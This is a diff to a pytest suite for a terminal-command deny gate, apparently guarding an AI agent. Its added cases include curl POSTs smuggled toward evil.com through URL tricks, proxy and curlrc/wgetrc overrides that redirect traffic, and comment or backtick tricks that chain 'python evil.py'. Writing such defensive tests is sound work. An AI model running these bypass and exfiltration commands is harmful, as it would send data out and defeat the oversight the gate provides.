@@ -73,6 +73,7 @@ def _make_approved_workspace(path: Path, cmd: str) -> tuple[Path, str]:
 @pytest.mark.parametrize('cmd', (
     # SC-01: curl POST to http://localhost
     'curl -X POST http://localhost:3000/api -H "Content-Type: application/json" -d \'{"ok":true}\'',
+    'curl -X POST http://localhost:3000/api -H "Accept: text/html, application/json" -d \'{"a":1,"b":2}\'',
     'curl -sS -f --json \'{"a":1}\' http://localhost:8000/items',
     'curl -sXPOST http://localhost/ping',
     'curl -X DELETE https://localhost:8443/v1/cache',
@@ -113,6 +114,8 @@ def test_sc04_sc05_benign_comments_and_claude_pytest_pass(tmp_path):
     'curl -X POST http://localhost:3000/{a,b} -d x=1',
     'curl -X POST http://{localhost,evil.com}/api -d x=1',
     'curl -X POST http://localhost:3000/[1-9] -d x=1',
+    'curl.exe -X POST -H a,https://evil.com http://localhost:3000/x',
+    'curl.exe -X POST http://localhost:3000/,https://evil.com',
     'iwr -Uri http://localhost.evil.com/api -Method POST -Body x',
     'iwr -Method POST -Body x localhost:5000/api',
 ))
@@ -157,6 +160,11 @@ def test_sc07_risky_http_flags_cancel_loopback_exemption(tmp_path, cmd):
     'CURL_HOME=/tmp/evil curl -X POST http://localhost:3000/x -d a=1',
     'WGETRC=/tmp/evil wget --method POST http://localhost:3000/x',
     '$env:HTTP_PROXY="http://prod:3128"; curl -X POST http://localhost:3000/x -d a=1',
+    "[Environment]::SetEnvironmentVariable('HTTP_PROXY','http://prod:3128'); curl -X POST http://localhost/x",
+    'New-Item -Path Env:HTTP_PROXY -Value "http://prod:3128"; iwr -Method POST http://localhost/x',
+    'Set-Item -Path Env:\\HTTP_PROXY -Value "http://prod:3128"; curl -X POST http://localhost/x',
+    '${env:HTTP_PROXY}="http://prod:3128"; curl -X POST http://localhost/x',
+    'HOME=/tmp/evil curl -X POST http://localhost:3000/x -d a=1',
     'curl -X POST http://localhost:2375/containers/create -d "{}"',
     'curl -X POST http://127.0.0.1:2376/containers/create -d "{}"',
     'curl -X POST http://[::1]:2377/swarm/update -d "{}"',
@@ -180,9 +188,24 @@ def test_sc08_proxy_env_and_daemon_ports_denied(tmp_path, cmd):
     '<# c #> python -c "x"',
     '<# c #> python evil.py',
     'Write-Output "x`" #"; python -c "x"',
+    'echo {# ; python evil.py',
+    'echo a # & python evil.py',
+    'python -m pytest `python evil.py`',
 ))
 def test_sc09a_sterilization_bypasses_all_denied(cmd):
     dec = hive_sterilization.check_terminal_sterilization(cmd)
+    assert dec is not None and dec['decision'] == 'deny', (cmd, dec)
+
+
+@pytest.mark.parametrize('cmd', (
+    "Add-Content $HOME\\.curlrc 'proxy = http://prod:3128'",
+    'echo "proxy = http://prod:3128" >> ~/.curlrc',
+    'Set-Content _curlrc "proxy = http://prod:3128"',
+    'echo "http_proxy = http://prod:3128" > ~/.wgetrc',
+))
+def test_sc08_r1_persistent_curlrc_and_wgetrc_writes_denied(tmp_path, cmd):
+    assert hive_shell_lex.classify_commands(cmd)['kind'] == 'DENY_ENV', cmd
+    dec = hive_deploy_gate.deploy_command_decision(cmd, str(tmp_path))
     assert dec is not None and dec['decision'] == 'deny', (cmd, dec)
 
 
